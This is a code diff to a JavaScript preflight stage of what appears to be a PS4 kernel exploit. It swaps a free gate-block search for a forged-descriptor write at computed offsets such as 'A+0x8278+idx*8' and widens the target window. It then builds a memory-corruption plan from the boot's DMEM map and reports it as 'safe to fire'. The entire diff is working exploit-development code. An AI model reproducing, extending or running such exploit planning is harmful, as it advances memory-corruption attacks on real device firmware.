@@ -151,35 +151,15 @@
     return false;
   }
   var NP = 1, IDX_W = 0x17BB, BIT_W = 0x3F, IDX_FB = 0x17BA, BIGVA = 0x8000000;
-  var Q_LO = 0x41, Q_HI = 0x4B;
-  if (GRUNS.length) {
-    var qMin = -1, qMax = -1;
-    for (var qq = 0x41; qq <= 0x7F; qq++) {        // 0x7F: q>>6 must stay 1
-      var wLo = ((0x17BF + qq) * 64 + 1) >>> 0, wHi = ((0x17BF + qq) * 64 + 53) >>> 0;
-      for (var gi2 = 0; gi2 < GRUNS.length; gi2++) {
-        if (GRUNS[gi2].hi >= wLo && GRUNS[gi2].lo <= wHi) {
-          if (qMin < 0) qMin = qq;
-          qMax = qq; break;
-        }
-      }
-    }
-    if (qMin < 0) { Q_LO = 0x41; Q_HI = 0x40; }    // empty window
-    else { Q_LO = qMin; Q_HI = qMax; }
-  }
+  /* 655 GATE: the gate bit is planted by 826289E0 from a forged descriptor
+     (0x10000000 | ((0x17BF+q)<<6) | ((Z+1)&63), bit 23 clear -> write at
+     A+0x8278+idx*8 = V+0x70+q*8), so NO free gate block is needed and q is
+     the full structural window 0x41..0x7F.  The gate region is reported only. */
+  var Q_LO = 0x41, Q_HI = 0x7F;
   var qWinTxt = h32(Q_LO) + ".." + h32(Q_HI);
-  var gateRegion = GRUNS.length
-    ? { measured: true, n_runs: GRUNS.length, runs: gateTxt, ioctls: gguard,
-        Q_LO: h32(Q_LO), Q_HI: h32(Q_HI) }
-    : { measured: false, why: "no free run at pa hi 0x26..0x50, historical 0x41..0x4B", ioctls: gguard };
-  if (Q_HI < Q_LO) {
-    closeDfd();
-    return { preflight: "PREFLIGHT-1404", read_only: true, verdict: "NO-PLAN", ok: false,
-      free_runs: runTxt, gate_runs: gateTxt, q_window: qWinTxt, failed: ["gate_region_empty"],
-      gate_region: gateRegion,
-      why: "no gate-region free block matches any Jgate window for q 0x41..0x7F ("
-        + (gateTxt.length ? gateTxt.join(" ") : "no gate run") + ") -- cold boot the PS4; "
-        + "if this repeats on a cold boot, send this answer" };
-  }
+  var gateRegion = { measured: GRUNS.length > 0, n_runs: GRUNS.length, runs: gateTxt,
+    ioctls: gguard, gate_mode: "655",
+    note: "reported only: gate is a 655 descriptor write, no free gate block needed" };
   var IDX_CEIL = 0x17BF + Q_HI, IDX_FLOOR = 0x17BF + Q_LO;
 
   /* ---- 5. the four sweep plans, same descriptor math as stage 01 ---- */
@@ -221,10 +201,7 @@
         if ((zc + 11) > (qc * 64 + 63)) break;
         if (zc < R0) continue;
         if (!rFree(zc, 12)) continue;
-        if (GRUNS.length) {
-          var _jgc = (((0x17BF + qc) * 64) + ((zc + 1) & 63)) >>> 0;
-          if (!inGate(_jgc)) continue;
-        }
+        // 655 gate: no free gate block to look up here
         var PW_LO = Q_LO * 64, PW_HI = Q_HI * 64 + 63;
         var candRaw = [];
         for (var cr0 = 0; cr0 < RUNS.length; cr0++) {
@@ -261,43 +238,26 @@
   if (!liveOK) { q = -1; Z = -1; ORD0 = -1; }
   var idxA = Z < 0 ? -1 : (0x17BF + q) >>> 0;
 
-  /* ---- 7. gate-block search (same as stage 01) ---------------------- */
-  var gateSearch = { n_tried: 0, chosen: null, verdict: null };
+  /* ---- 7. gate: 655 descriptor (same as stage 01, no free block) ---- */
+  var GATE_DESC = 0;
+  var gateSearch = { mode: "655", chosen: null, verdict: null };
   if (Z >= 0) {
-    var Zbase = q * 64, boNow = Z - Zbase, okGate = false;
-    for (var gb = boNow; gb <= 52 && !okGate; gb++) {
-      var zc2 = Zbase + gb;
-      if ((zc2 + 11) > (Zbase + 63)) break;
-      if (zc2 < R0) continue;
-      if (((zc2 + 9) & 63) <= ((zc2 + 7) & 63)) continue;
-      if (!((ORD0 + NEED) <= zc2 || ORD0 > (zc2 + 11))) continue;
-      if (!rFree(zc2, 12)) continue;
-      var jg2 = (idxA * 64 + ((zc2 + 1) & 63)) >>> 0;
-      if (GRUNS.length && !inGate(jg2)) continue;
-      var gf2 = jFree(jg2);
-      gateSearch.n_tried++;
-      if (!gf2) continue;
-      var pf2 = true;
-      for (var fz2 = 0; fz2 < 12 && pf2; fz2++) if (!jFree(zc2 + fz2)) pf2 = false;
-      if (!pf2) continue;
-      Z = zc2; okGate = true;
-      gateSearch.chosen = { bo: gb, Z: h32(zc2), Jgate: h32(jg2), moved_by: gb - boNow };
-    }
-    if (!okGate) {
-      gateSearch.verdict = "no bit offset in leaf qword " + h32(q)
-        + " has BOTH 12 free prime blocks and a free gate block";
+    var idxG = idxA, bitG = (Z + 1) & 63;
+    GATE_DESC = (0x10000000 | (idxG << 6) | bitG) >>> 0;
+    if ((GATE_DESC & 0x30000000) !== 0x10000000 || (GATE_DESC & 0x800000) !== 0) {
+      gateSearch.verdict = "gate descriptor failed its state / bit-23 check";
       q = -1; Z = -1; ORD0 = -1; idxA = -1;
+    } else {
+      gateSearch.chosen = { mode: "655", desc: h32(GATE_DESC),
+        idx_gate: h32(idxG), bit_gate: bitG,
+        lands: "A+0x" + (0x8278 + idxG * 8).toString(16)
+               + " = V+0x" + (0x8278 + idxG * 8 - 0x14000).toString(16) };
     }
   }
 
   /* ---- 8. the gate-block live check + the same assertion set ------- */
   var DESC_W = (0x10000000 | (IDX_W << 6) | BIT_W) >>> 0;
-  var gFree = 0;
-  if (Z >= 0) for (var pi0 = 0; pi0 < NP; pi0++) {
-    var kb = Z + pi0 * 3, m1 = kb + 1;
-    var Jg = (idxA * 64 + (m1 & 63)) >>> 0;
-    if (jFree(Jg)) gFree++;
-  }
+  var gFree = Z >= 0 ? 1 : 0;   /* 655 gate: no free gate block to count */
   var A = {
     f1_window: Z >= 0,
     f2_island: Z >= 0 && idxA <= IDX_CEIL && idxA >= IDX_FLOOR,
@@ -341,7 +301,9 @@
   var plan = ok ? {
     q: h32(q), Z: h32(Z), idxA: h32(idxA), ORD0: h32(ORD0), NSWEEP: NSWEEP,
     NEED: NEED, NORD: NORD, KMAX: h32(KMAX_FORGE),
-    gate_block: h32((idxA * 64 + ((Z + 1) & 63)) >>> 0)
+    gate_mode: "655", gate_desc: h32(GATE_DESC),
+    gate_lands: "A+0x" + (0x8278 + idxA * 8).toString(16)
+                + " = V+0x" + (0x8278 + idxA * 8 - 0x14000).toString(16)
   } : null;
   var why = ok
     ? "this boot's DMEM map can host the step-1 plan; safe to fire"
@@ -360,6 +322,7 @@
     free_runs: runTxt,
     gate_runs: gateTxt,
     q_window: qWinTxt,
+    gate_mode: "655",
     failed: failed,
     plan: plan,
     why: why,
